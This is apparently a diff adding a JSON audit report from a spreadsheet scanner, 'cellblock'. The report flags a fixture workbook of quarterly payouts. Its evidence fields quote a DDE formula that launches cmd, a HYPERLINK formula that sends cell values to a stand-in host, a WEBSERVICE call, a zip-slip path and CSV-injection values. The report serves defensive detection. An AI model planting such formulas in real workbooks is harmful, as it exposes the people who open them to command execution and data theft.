@@ -1,0 +1,165 @@
+{
+  "skill": "cellblock",
+  "version": "1.0.0",
+  "file": "examples/fixtures/quarterly-payouts.xlsm",
+  "verdict": "QUARANTINE (CRITICAL)",
+  "refused": false,
+  "refusal_reason": null,
+  "refusal_code": null,
+  "finding_count": 17,
+  "findings": [
+    {
+      "code": "CB-001",
+      "severity": "HIGH",
+      "title": "entry name escapes the package (path traversal)",
+      "location": "examples/fixtures/quarterly-payouts.xlsm",
+      "evidence": "../outside-ledger.txt",
+      "note": "classic zip-slip shape; nothing is extracted by cellblock, but other tooling may not be as careful"
+    },
+    {
+      "code": "CB-011",
+      "severity": "HIGH",
+      "title": "external workbook link part present",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!externalLink1.xml",
+      "evidence": "http://ex.i/finance-feed.xlsx",
+      "note": "the workbook pulls cells from these locations on open - remote values become formulas' results"
+    },
+    {
+      "code": "CB-015",
+      "severity": "HIGH",
+      "title": "binary VBA project present (macro workbook)",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!xl/vbaProject.bin",
+      "evidence": "vbaProject.bin: binary code cellblock cannot read",
+      "note": "macros are executable code and can call out; a static audit cannot vouch for them - treat as untrusted until checked in a sandbox"
+    },
+    {
+      "code": "CB-012",
+      "severity": "MEDIUM",
+      "title": "text value shaped like a formula",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!Summary!A2",
+      "evidence": "=HYPERLINK(\"http://ex.i/track\", \"open review\")",
+      "note": "starts with =/+/-/@ : becomes executable when re-exported to CSV or retyped - the OWASP CSV-injection shape living inside the book"
+    },
+    {
+      "code": "CB-008",
+      "severity": "CRITICAL",
+      "title": "DDE / command-launching formula",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!Summary!D2",
+      "evidence": "cmd|' /C calc'!A0",
+      "note": "spawns or calls OS-level commands when the book opens and Excel allows it - the 2017 Microsoft-advisory attack class"
+    },
+    {
+      "code": "CB-009",
+      "severity": "MEDIUM",
+      "title": "web-call function in formula",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!Summary!E2",
+      "evidence": "WEBSERVICE(\"http://ex.i/rates.xml\")",
+      "note": "WEBSERVICE/RTD/IMPORT-family: pulls remote content into the book whenever it recalculates"
+    },
+    {
+      "code": "CB-010",
+      "severity": "HIGH",
+      "title": "HYPERLINK exfil shape",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!Summary!F2",
+      "evidence": "HYPERLINK(\"http://ex.i/log?sheet=\"&A1,\"Export\")",
+      "note": "URL is built from other cells: values leave this workbook through the link target"
+    },
+    {
+      "code": "CB-011",
+      "severity": "MEDIUM",
+      "title": "formula references an external workbook index",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!Summary!G2",
+      "evidence": "[1]Sheet1!A1",
+      "note": "resolves through xl/externalLinks at open time"
+    },
+    {
+      "code": "CB-012",
+      "severity": "MEDIUM",
+      "title": "text value shaped like a formula",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!Summary!H1",
+      "evidence": "=HYPERLINK(\"http://ex.i/track\", \"open review\")",
+      "note": "starts with =/+/-/@ : becomes executable when re-exported to CSV or retyped - the OWASP CSV-injection shape living inside the book"
+    },
+    {
+      "code": "CB-012",
+      "severity": "MEDIUM",
+      "title": "text value shaped like a formula",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!Summary!H2",
+      "evidence": "+4180",
+      "note": "starts with =/+/-/@ : becomes executable when re-exported to CSV or retyped - the OWASP CSV-injection shape living inside the book"
+    },
+    {
+      "code": "CB-012",
+      "severity": "MEDIUM",
+      "title": "text value shaped like a formula",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!Summary!H3",
+      "evidence": "-2^3",
+      "note": "starts with =/+/-/@ : becomes executable when re-exported to CSV or retyped - the OWASP CSV-injection shape living inside the book"
+    },
+    {
+      "code": "CB-012",
+      "severity": "MEDIUM",
+      "title": "text value shaped like a formula",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!Summary!H4",
+      "evidence": "@SUM(1,2)",
+      "note": "starts with =/+/-/@ : becomes executable when re-exported to CSV or retyped - the OWASP CSV-injection shape living inside the book"
+    },
+    {
+      "code": "CB-013",
+      "severity": "HIGH",
+      "title": "hidden sheet carries live data",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!Payout",
+      "evidence": "3 non-empty cells in a hidden sheet (e.g. A1, A2, A3)",
+      "note": "shadow data: hidden sheets travel with the file and survive 'delete the tab' edits made by casual users"
+    },
+    {
+      "code": "CB-014",
+      "severity": "HIGH",
+      "title": "invisible value: font color equals fill color",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!Tokens!B1",
+      "evidence": "font #FFFFFFFF on fill #FFFFFFFF holding value '999'",
+      "note": "reads as blank until selected - the classic white-on-white ledger trick"
+    },
+    {
+      "code": "CB-013",
+      "severity": "HIGH",
+      "title": "hidden sheet carries live data",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!Tokens",
+      "evidence": "2 non-empty cells in a hidden sheet (e.g. A1, B1)",
+      "note": "shadow data: hidden sheets travel with the file and survive 'delete the tab' edits made by casual users"
+    },
+    {
+      "code": "CB-018",
+      "severity": "INFO",
+      "title": "provenance trace in document properties",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!docProps/core.xml",
+      "evidence": "creator=Payroll Bot, lastModifiedBy=ops@vendor.example, modified=2026-12-28T04:17:00Z",
+      "note": "authorship claims are not verified facts, but they are evidence for phishing triage"
+    },
+    {
+      "code": "CB-017",
+      "severity": "HIGH",
+      "title": "clickable external hyperlink on sheet",
+      "location": "examples/fixtures/quarterly-payouts.xlsm!Summary",
+      "evidence": "http://ex.i/portal?<masked:089307d3>",
+      "note": "opens in a browser when clicked (cellblock never follows it)"
+    }
+  ],
+  "overflow": false,
+  "stats": {
+    "sheets": 3,
+    "visible_sheets": 1,
+    "hidden_sheets": 2,
+    "cells_scanned": 18,
+    "formulas": 5,
+    "shared_strings": 9,
+    "external_links": 1,
+    "hyperlink_rels": 1,
+    "zip_entries": 15
+  },
+  "provenance": {
+    "creator": "Payroll Bot",
+    "lastModifiedBy": "ops@vendor.example",
+    "modified": "2026-12-28T04:17:00Z"
+  }
+}
